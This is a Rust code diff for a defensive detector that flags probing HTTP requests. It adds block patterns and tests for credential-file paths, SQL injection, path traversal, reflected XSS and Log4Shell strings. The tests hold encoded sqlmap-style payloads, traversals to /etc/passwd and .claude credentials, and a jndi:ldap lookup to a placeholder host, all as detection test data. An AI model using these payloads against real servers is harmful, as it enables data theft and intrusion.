@@ -5,6 +5,7 @@ use ipnet::IpNet;
 
 use crate::detector::Detector;
 use crate::detectors::netkey::source_key;
+use crate::http_path::{decode_query, normalize_path_full, split_target, sql_canonical};
 use crate::models::{Action, DetectionSignal, EventType, NormalizedEvent};
 
 /// Default prefix paths (`starts_with` on the raw request target).
@@ -32,17 +33,34 @@ pub fn default_segment_paths() -> Vec<String> {
         "/.DS_Store",
         "/.htpasswd",
         "/vendor/phpunit",
+        // 2026-10-22 production review: credential files of developer and
+        // AI-agent tooling, Vite dev-server file access (CVE-2025-30208).
+        "/.claude",
+        "/.docker",
+        "/.npmrc",
+        "/.netrc",
+        "/.pypirc",
+        "/.gitconfig",
+        "/@fs/",
     ]
     .iter()
     .map(|s| s.to_string())
     .collect()
 }
 
-/// Default query patterns: case-insensitive substrings of the query string,
-/// checked on the raw query and after one and two percent-decodes
-/// (`%252e%252e%252f` → `%2e%2e%2f` → `../`). Each is an exploit primitive
-/// that has no business in a normal query (pearcmd/peclcmd LFI→RCE, PHP-CGI
-/// argument injection, path traversal to system files, Log4Shell).
+/// Default query patterns: case-insensitive substrings looked for in the
+/// query string and in the path. Checked on the raw text, after one and two
+/// percent-decodes (`%252e%252e%252f` → `%2e%2e%2f` → `../`) and on the
+/// SQL-folded form ([`sql_canonical`] of the form-decoded text: `+` = space,
+/// `/**/` comments and whitespace runs = one space). Each is an exploit
+/// primitive that has no business in a normal URL (pearcmd/peclcmd LFI→RCE,
+/// PHP-CGI argument injection, traversal to system files, Log4Shell, SQL
+/// injection, reflected XSS).
+///
+/// The SQL patterns are multi-word on purpose: a shop search or a library
+/// catalogue gets plain words (`select`, `union`, even the title "European
+/// Union select committee"), so `union select` alone is not a default — only
+/// `union select` followed by a typical injection token.
 pub fn default_query_patterns() -> Vec<String> {
     [
         "pearcmd",
@@ -56,6 +74,32 @@ pub fn default_query_patterns() -> Vec<String> {
         "php://filter",
         "php://input",
         "jndi:",
+        // SQL injection (sqlmap and manual probes, 2026-10-22 review).
+        "union all select",
+        "union distinct select",
+        "union select null",
+        "union select 0x",
+        "union select 1",
+        "union select '",
+        "union select \"",
+        "union select (",
+        "union select @@",
+        "union select char(",
+        "union select concat",
+        "union select md5(",
+        "extractvalue(",
+        "updatexml(",
+        "information_schema",
+        "concat(0x",
+        "sleep(",
+        "benchmark(",
+        "waitfor delay",
+        "dbms_pipe.receive_message(",
+        "' or '1'='1",
+        "\" or \"1\"=\"1",
+        "' or 1=1",
+        // Reflected XSS.
+        "<script",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -71,47 +115,36 @@ pub fn default_exact_paths() -> Vec<String> {
     ["/mcp", "/api/mcp", "/v1/models"].iter().map(|s| s.to_string()).collect()
 }
 
-/// Decode `%XX` escapes (invalid escapes are kept verbatim; `+` untouched).
-pub fn percent_decode(input: &str) -> String {
-    let bytes = input.as_bytes();
-    let mut out = Vec::with_capacity(bytes.len());
-    let mut i = 0;
-    while i < bytes.len() {
-        if bytes[i] == b'%' && i + 2 < bytes.len() {
-            let hex = |b: u8| (b as char).to_digit(16);
-            if let (Some(h), Some(l)) = (hex(bytes[i + 1]), hex(bytes[i + 2])) {
-                out.push((h * 16 + l) as u8);
-                i += 3;
-                continue;
-            }
-        }
-        out.push(bytes[i]);
-        i += 1;
-    }
-    String::from_utf8_lossy(&out).into_owned()
-}
+pub use crate::http_path::percent_decode;
 
 /// Detects HTTP requests to suspicious/probed paths.
 ///
-/// A single hit produces an immediate detection signal. Four match kinds:
-/// `paths` (prefix of the raw target, case-sensitive — the historic
-/// behaviour), `segment_paths` (segment anywhere in the path), `query_patterns`
-/// (substring of the query after up to two percent-decodes) and `exact_paths`.
+/// A single hit produces an immediate detection signal. Match kinds:
+/// `paths` (prefix, case-sensitive, of the raw target **or** of the
+/// normalised path — see [`crate::http_path`] — so `//xmlrpc.php` and
+/// `/%78mlrpc.php` match `/xmlrpc.php`), `segment_paths` (segment anywhere
+/// in the path), `query_patterns` (substring of the query or of the path,
+/// raw / decoded / SQL-folded), `exact_paths`, and a path traversal that
+/// climbs above the root (`/cgi-bin/.%2e/.%2e/bin/sh`).
 pub struct PathProbeDetector {
     paths: Vec<String>,
     /// Lower-cased segment patterns.
     segment_paths: Vec<String>,
     /// Lower-cased query substrings.
     query_patterns: Vec<String>,
+    /// `query_patterns` folded with [`sql_canonical`] (same order).
+    query_patterns_folded: Vec<String>,
     /// Lower-cased exact paths without trailing `/`.
     exact_paths: Vec<String>,
+    /// Flag a `..` that escapes the document root.
+    detect_traversal: bool,
     ban_duration: Duration,
     /// IPv6 ban prefix (128 = per address, the default here).
     ipv6_prefix: u8,
 }
 
 impl PathProbeDetector {
-    /// All defaults: prefix, segment, query and exact lists.
+    /// All defaults: prefix, segment, query and exact lists, traversal on.
     pub fn new() -> Self {
         Self::with_config(default_probe_paths(), Duration::from_secs(259200)) // 72h
             .with_extended_matching(
@@ -119,16 +152,20 @@ impl PathProbeDetector {
                 default_query_patterns(),
                 default_exact_paths(),
             )
+            .with_traversal_detection(true)
     }
 
     /// Create with custom prefix paths and ban duration (prefix matching
-    /// only; add the other kinds with [`Self::with_extended_matching`]).
+    /// only; add the other kinds with [`Self::with_extended_matching`] and
+    /// [`Self::with_traversal_detection`]).
     pub fn with_config(paths: Vec<String>, ban_duration: Duration) -> Self {
         Self {
             paths,
             segment_paths: Vec::new(),
             query_patterns: Vec::new(),
+            query_patterns_folded: Vec::new(),
             exact_paths: Vec::new(),
+            detect_traversal: false,
             ban_duration,
             ipv6_prefix: 128,
         }
@@ -142,13 +179,22 @@ impl PathProbeDetector {
         exact_paths: Vec<String>,
     ) -> Self {
         let clean = |v: Vec<String>| -> Vec<String> {
-            v.into_iter()
-                .map(|p| p.trim().to_ascii_lowercase())
-                .filter(|p| !p.is_empty())
-                .collect()
+            let mut out: Vec<String> = Vec::with_capacity(v.len());
+            for p in v {
+                let p = p.trim().to_lowercase();
+                if !p.is_empty() && !out.contains(&p) {
+                    out.push(p);
+                }
+            }
+            out
         };
         self.segment_paths = clean(segment_paths);
         self.query_patterns = clean(query_patterns);
+        self.query_patterns_folded = self
+            .query_patterns
+            .iter()
+            .map(|p| sql_canonical(p).trim().to_string())
+            .collect();
         self.exact_paths = clean(exact_paths)
             .into_iter()
             .map(|p| {
@@ -156,6 +202,14 @@ impl PathProbeDetector {
                 if t.is_empty() { "/".to_string() } else { t.to_string() }
             })
             .collect();
+        self
+    }
+
+    /// Flag requests whose path climbs above the root with `..` (after one
+    /// or two percent-decodes). Off for [`Self::with_config`], on for
+    /// [`Self::new`] and the plugin default.
+    pub fn with_traversal_detection(mut self, on: bool) -> Self {
+        self.detect_traversal = on;
         self
     }
 
@@ -204,47 +258,89 @@ impl PathProbeDetector {
         None
     }
 
+    /// First query pattern found in any of the plain haystacks or (folded
+    /// pattern) in any of the SQL-folded haystacks.
+    fn query_pattern_match(&self, plain: &[&str], folded: &[&str]) -> Option<String> {
+        for (pat, pat_folded) in self.query_patterns.iter().zip(&self.query_patterns_folded) {
+            if plain.iter().any(|h| h.contains(pat.as_str()))
+                || (!pat_folded.is_empty()
+                    && folded.iter().any(|h| h.contains(pat_folded.as_str())))
+            {
+                return Some(pat.clone());
+            }
+        }
+        None
+    }
+
     /// Which pattern (and of which kind) matched the request target.
     fn match_target(&self, target: &str) -> Option<(&'static str, String)> {
-        if let Some(p) = self.matches_probe_path(target) {
+        let once = normalize_path_full(target, 1);
+        if let Some(p) = self
+            .matches_probe_path(target)
+            .or_else(|| self.matches_probe_path(&once.path))
+        {
             return Some(("path", p.to_string()));
         }
-        if self.segment_paths.is_empty() && self.query_patterns.is_empty() && self.exact_paths.is_empty() {
+        if self.segment_paths.is_empty()
+            && self.query_patterns.is_empty()
+            && self.exact_paths.is_empty()
+            && !self.detect_traversal
+        {
             return None;
         }
-        let (path, query) = match target.split_once('?') {
-            Some((p, q)) => (p, q),
-            None => (target, ""),
-        };
-        let path = path.split('#').next().unwrap_or(path);
-        let path_lc = path.to_ascii_lowercase();
+        let (raw_path, query) = split_target(target);
+        let raw_path_lc = raw_path.to_lowercase();
+        let once_lc = once.path.to_lowercase();
+        // Second decode only when the first one left escapes behind.
+        let twice = once
+            .path
+            .contains('%')
+            .then(|| normalize_path_full(target, 2));
+        let twice_lc = twice.as_ref().map(|t| t.path.to_lowercase());
 
         if !self.exact_paths.is_empty() {
-            let trimmed = path_lc.trim_end_matches('/');
+            let trimmed = once_lc.trim_end_matches('/');
             let norm = if trimmed.is_empty() { "/" } else { trimmed };
             if let Some(e) = self.exact_paths.iter().find(|e| e.as_str() == norm) {
                 return Some(("exact path", e.clone()));
             }
         }
         if !self.segment_paths.is_empty() {
-            if let Some(m) = Self::segment_match(&self.segment_paths, &path_lc) {
-                return Some(("path segment", m.to_string()));
-            }
-            if path_lc.contains('%') {
-                let decoded = percent_decode(&path_lc).to_ascii_lowercase();
-                if let Some(m) = Self::segment_match(&self.segment_paths, &decoded) {
+            for hay in [Some(&once_lc), twice_lc.as_ref(), Some(&raw_path_lc)]
+                .into_iter()
+                .flatten()
+            {
+                if let Some(m) = Self::segment_match(&self.segment_paths, hay) {
                     return Some(("path segment", m.to_string()));
                 }
             }
         }
-        if !self.query_patterns.is_empty() && !query.is_empty() {
-            let raw = query.to_ascii_lowercase();
-            let once = percent_decode(&raw).to_ascii_lowercase();
-            let twice = percent_decode(&once).to_ascii_lowercase();
-            for pat in &self.query_patterns {
-                if raw.contains(pat.as_str()) || once.contains(pat.as_str()) || twice.contains(pat.as_str()) {
-                    return Some(("query pattern", pat.clone()));
-                }
+        if self.detect_traversal
+            && (once.escapes_root || twice.as_ref().is_some_and(|t| t.escapes_root))
+        {
+            return Some(("path traversal", "..".to_string()));
+        }
+        if !self.query_patterns.is_empty() {
+            // Path: raw, decoded once / twice (already resolved).
+            let mut plain: Vec<&str> = vec![raw_path_lc.as_str(), once_lc.as_str()];
+            if let Some(t) = twice_lc.as_deref() {
+                plain.push(t);
+            }
+            let path_folded = sql_canonical(twice_lc.as_deref().unwrap_or(&once_lc));
+            let mut folded: Vec<&str> = vec![path_folded.as_str()];
+            // Query: raw, decoded once / twice (`+` kept, the historic
+            // behaviour), and form-decoded twice then SQL-folded.
+            let (q_raw, q_once, q_twice, q_folded);
+            if !query.is_empty() {
+                q_raw = query.to_lowercase();
+                q_once = percent_decode(&q_raw).to_lowercase();
+                q_twice = percent_decode(&q_once).to_lowercase();
+                q_folded = sql_canonical(&decode_query(&decode_query(query)));
+                plain.extend([q_raw.as_str(), q_once.as_str(), q_twice.as_str()]);
+                folded.push(q_folded.as_str());
+            }
+            if let Some(m) = self.query_pattern_match(&plain, &folded) {
+                return Some(("query pattern", m));
             }
         }
         None
@@ -657,6 +753,180 @@ mod tests {
         assert_eq!(det.process(&ev).unwrap().source_ip.prefix_len(), 128);
         let det = PathProbeDetector::new().with_ipv6_prefix(64);
         assert_eq!(det.process(&ev).unwrap().source_ip.to_string(), "2001:db8:1:2::/64");
+    }
+
+    // --- 2026-10-22 production review: normalisation, new defaults ---
+
+    fn kind_of(det: &PathProbeDetector, path: &str) -> Option<String> {
+        hit(det, path).map(|s| s.reason)
+    }
+
+    #[test]
+    fn rewritten_prefix_paths_still_match() {
+        // nginx merges slashes and decodes before routing, WordPress serves
+        // all of these as /xmlrpc.php.
+        let det = PathProbeDetector::new();
+        for p in [
+            "//xmlrpc.php",
+            "/%78mlrpc.php",
+            "/./xmlrpc.php",
+            "///wp-login.php?action=lostpassword",
+            "/wp-includes/../xmlrpc.php",
+            "http://node-a.example.org/xmlrpc.php",
+        ] {
+            let r = kind_of(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(r.contains("suspicious path"), "{p}: {r}");
+        }
+        // The raw target is still checked too: legacy configured prefixes
+        // with encodings keep working.
+        let det =
+            PathProbeDetector::with_config(vec!["/cgi-bin/.%2e".into()], Duration::from_secs(60));
+        assert!(hit(&det, "/cgi-bin/.%2e/.%2e/bin/sh").is_some());
+    }
+
+    #[test]
+    fn credential_file_probes_are_caught_in_every_encoding() {
+        let det = PathProbeDetector::new();
+        for p in [
+            "/.claude/.credentials.json",
+            "/.claude/settings.json",
+            "/.claude/settings.local.json",
+            "/../.claude/.credentials.json",
+            "/../../.claude/settings.json",
+            "/%2e%2e%2f.claude%2f.credentials.json",
+            "/..%2f.claude%2f.credentials.json",
+            "/%2e%2e%2f%2e%2e%2fhome%2fadmin%2f.claude%2f.credentials.json",
+            "/%252e%252e%252f.claude%252f.credentials.json",
+            "/.docker/config.json",
+            "/.npmrc",
+            "/.aws/credentials",
+            "/.netrc",
+            "/%2egitconfig",
+            "/%2eenv",
+            "/.%65%6e%76.%70%72%6f%64%75%63%74%69%6f%6e",
+            "/@fs/etc/passwd?raw??",
+            "/@fs/C:/Windows/win.ini",
+        ] {
+            let r = kind_of(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(
+                r.contains("path segment") || r.contains("suspicious path"),
+                "{p}: {r}"
+            );
+        }
+        for p in [
+            "/.dockerignore-guide",
+            "/blog/claude-code-tips",
+            "/fs/etc",
+            "/npmrc-explained",
+            "/@font/x.woff",
+        ] {
+            assert!(hit(&det, p).is_none(), "{p} must not match");
+        }
+    }
+
+    #[test]
+    fn traversal_above_root_is_caught() {
+        let det = PathProbeDetector::new();
+        for p in [
+            "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh",
+            "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/sh",
+            "/icons/../../../../etc/hosts",
+            "/static/%252e%252e/%252e%252e/%252e%252e/x",
+        ] {
+            let r = kind_of(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(r.contains("traversal") || r.contains("pattern"), "{p}: {r}");
+        }
+        for p in ["/a/b/../c", "/kontakt/./index.html", "/x/..", "/a/..b/c"] {
+            assert!(hit(&det, p).is_none(), "{p} must not match");
+        }
+        let off = PathProbeDetector::new().with_traversal_detection(false);
+        assert!(hit(&off, "/icons/../../../../srv/x").is_none());
+    }
+
+    #[test]
+    fn attack_patterns_are_also_looked_for_in_the_path() {
+        let det = PathProbeDetector::new();
+        for p in [
+            "/index.php/union%20all%20select%20null",
+            "/download/..%2fetc/hosts",
+            "/search/%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+            "/x/%24%7Bjndi:ldap://h.example/a%7D",
+        ] {
+            let r = kind_of(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(r.contains("query pattern"), "{p}: {r}");
+        }
+    }
+
+    #[test]
+    fn sqli_and_xss_payloads_in_query_are_caught() {
+        let det = PathProbeDetector::new();
+        for p in [
+            // sqlmap against layered navigation (2026-10-22 review).
+            "/odziez.html?cat=5%27%20UNION%20ALL%20SELECT%20%27qkvjq%27%2CNULL--%20-",
+            "/odziez.html?price=1%20AND%20EXTRACTVALUE(5216%2CCONCAT(0x5c%2C0x71%2C(SELECT%20(ELT(5216%3D5216%2C1)))))",
+            "/nawigacja.html?p=1)+UNION+ALL+SELECT+NULL,NULL,NULL--+-",
+            "/biwak/uzdatnianie-wody.html?producent=12%22%20AND%20UPDATEXML(1%2CCONCAT(0x2e%2C0x7e)%2C1)--%20x",
+            "/items/browse?collection=1/**/UNION/**/SELECT/**/NULL--",
+            "/items/browse?sort_field=1%2F*%2A%2Funion%2F**%2Fselect%2F**%2F1,2,3",
+            "/node?id=1%20AND%20SLEEP(5)",
+            "/node?id=1;WAITFOR%20DELAY%20%270:0:5%27--",
+            "/node?id=1%27%20or%20%271%27=%271",
+            "/node?id=1'+OR+1=1--",
+            "/node?q=1+union+select+0x7171,2",
+            "/x?id=1%2527%2520union%2520all%2520select%2520null",
+            "/search?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E",
+            "/search?q=%3CScRiPt%20src%3D//x.example/a.js%3E",
+            "/x?id=(SELECT%20table_name%20FROM%20information_schema.tables)",
+        ] {
+            let r = kind_of(&det, p).unwrap_or_else(|| panic!("{p} must match"));
+            assert!(r.contains("query pattern"), "{p}: {r}");
+        }
+    }
+
+    #[test]
+    fn plain_search_words_are_not_sqli() {
+        let det = PathProbeDetector::new();
+        for p in [
+            "/catalogsearch/result/?q=select+union+jacket",
+            "/catalogsearch/result/?q=kurtka+select",
+            "/catalogsearch/result/index/?q=union+select",
+            "/cgi-bin/koha/opac-search.pl?q=european+union+select+committee",
+            "/cgi-bin/koha/opac-search.pl?idx=kw&q=union%20select%20committee%20report",
+            "/search/node?keys=select+from+where",
+            "/items/browse?search=sleep+deprivation&sort_field=added",
+            "/items/browse?search=deep+sleep+(2010)",
+            "/catalogsearch/result/?q=techy2cegcp7+or+23+pg_sleep+15",
+            "/catalogsearch/result/?q=benchmark+2024",
+            "/catalogsearch/result/?q=script+writing",
+            "/blog/order-by-date/?orderby=date&order=desc",
+            "/?s=information+schema",
+        ] {
+            assert!(
+                hit(&det, p).is_none(),
+                "{p} must not match: {:?}",
+                kind_of(&det, p)
+            );
+        }
+    }
+
+    #[test]
+    fn sqlmap_scan_is_banned_by_the_second_request() {
+        // ~50 requests in 2 min, all 200: the first is a baseline, the
+        // second already carries a payload. One path_probe signal scores
+        // 200 × 0.95 = 190 ≥ the default ban threshold of 100.
+        let det = PathProbeDetector::new();
+        let mk = |p: &str| {
+            let mut e = make_http_event("100.64.7.7", p, EventType::HttpRequest);
+            e.metadata.insert("status_code".into(), "200".into());
+            e
+        };
+        assert!(det.process(&mk("/odziez.html?cat=5")).is_none());
+        let s = det
+            .process(&mk(
+                "/odziez.html?cat=5%20ORDER%20BY%201--%20-%20UNION%20ALL%20SELECT%20NULL--%20-",
+            ))
+            .expect("second request must signal");
+        assert!(f32::from(s.severity) * s.confidence >= 100.0);
     }
 
     #[test]
